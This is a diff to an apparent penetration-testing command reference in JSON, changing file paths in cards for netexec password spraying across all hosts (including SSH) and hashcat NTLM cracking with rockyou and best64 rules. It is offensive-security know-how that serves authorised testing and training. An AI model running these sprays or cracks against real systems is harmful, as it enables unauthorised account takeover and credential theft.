@@ -12427,12 +12427,12 @@
     "explanation": "With the user's own password now known (from a config, history or reuse), sudo -l often shows rules it hid before. Any entry goes to the GTFOBins card"
    },
    {
-    "cmd": "nxc_plus -t $ALL_IPS_CSV -U ~/loot/users_local.txt -P ~/loot/passwords_local.txt --spray",
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -U users_local.txt -P passwords_local.txt --spray",
     "env": "kali",
-    "explanation": "Every user and password you have, against every protocol on every standalone box. Loot → Download lists saves both to ~/loot/. Then go to Linux Privilege Escalation with whatever this turned up"
+    "explanation": "Every user and password you have, against every protocol on every standalone box. Loot → Download lists saves both; run from that folder. Then go to Linux Privilege Escalation with whatever this turned up"
    },
    {
-    "cmd": "nxc ssh $ALL_IPS -u ~/loot/users_local.txt -p ~/loot/passwords_local.txt --continue-on-success",
+    "cmd": "nxc ssh $ALL_IPS -u users_local.txt -p passwords_local.txt --continue-on-success",
     "explanation": "Fallback: plain nxc if nxc_plus is missing or errors. SSH only",
     "env": "kali"
    }
@@ -22295,7 +22295,7 @@
     "explanation": "For a DOMAIN account hash. Using this form with a local account fails as though the hash were wrong, which is the usual confusion on this card"
    },
    {
-    "cmd": "cat ~/loot/hashes_*.txt | sort -u > ~/loot/nt.txt && hashcat -m 1000 ~/loot/nt.txt /usr/share/wordlists/rockyou.txt -r /usr/share/john/rules/best64.rule",
+    "cmd": "cat hashes_*.txt | sort -u > nt.txt && hashcat -m 1000 nt.txt /usr/share/wordlists/rockyou.txt -r /usr/share/john/rules/best64.rule",
     "explanation": "Crack the NT hash instead of passing it",
     "note": "A different workflow. Mode 1000 is NTLM. You do not need the plaintext to authenticate - crack only when you need the password itself, for a web login, a service, or reuse outside the domain."
    }
@@ -26761,7 +26761,7 @@
     "explanation": "NTLM (mode 1000) — what you get out of the SAM or impacket-secretsdump. Straight rockyou pass"
    },
    {
-    "cmd": "cat ~/loot/hashes_*.txt | sort -u > ~/loot/nt.txt && hashcat -m 1000 ~/loot/nt.txt /usr/share/wordlists/rockyou.txt -r /usr/share/john/rules/best64.rule",
+    "cmd": "cat hashes_*.txt | sort -u > nt.txt && hashcat -m 1000 nt.txt /usr/share/wordlists/rockyou.txt -r /usr/share/john/rules/best64.rule",
     "explanation": "Same NTLM hash with a rule file. best64 mutates every candidate, so it costs ~66x the time but catches Password1!, Summer2024 and friends"
    }
   ],
@@ -28977,7 +28977,7 @@
     "explanation": "Skip the nmap stage when you already have the scan"
    },
    {
-    "cmd": "nxc_plus -t $ALL_IPS_CSV -U ~/loot/users_domain.txt -P ~/loot/passwords_domain.txt --spray --spray-delay 30",
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -U users_domain.txt -P passwords_domain.txt --spray --spray-delay 30",
     "explanation": "Lists on both sides with a delay between rounds for a strict lockout policy"
    },
    {
